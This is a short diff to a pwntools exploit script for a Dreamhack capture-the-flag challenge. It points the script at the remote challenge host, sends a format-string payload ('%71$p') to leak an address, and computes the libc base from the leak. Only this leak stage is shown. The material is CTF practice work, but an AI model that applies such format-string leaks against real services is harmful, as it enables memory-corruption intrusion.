@@ -26,14 +26,14 @@ def GDB():
 
 
 if args.REMOTE:
-    p = remote('')
+    p = remote('host3.dreamhack.games', 22523)
 else:
     p = process([exe.path])
 GDB()
 sla(b'> ', b'1')
 sa(b'Input: ', b'%71$p')
 sla(b'> ', b'2')
-p.recvuntil(b'string_patched: ')
+p.recvuntil(b'string: ')
 libc_leak = int(p.recvline(), 16)
 log.info(f"libc_leak : {hex(libc_leak)}")
 libc.address = libc_leak - 0x18637
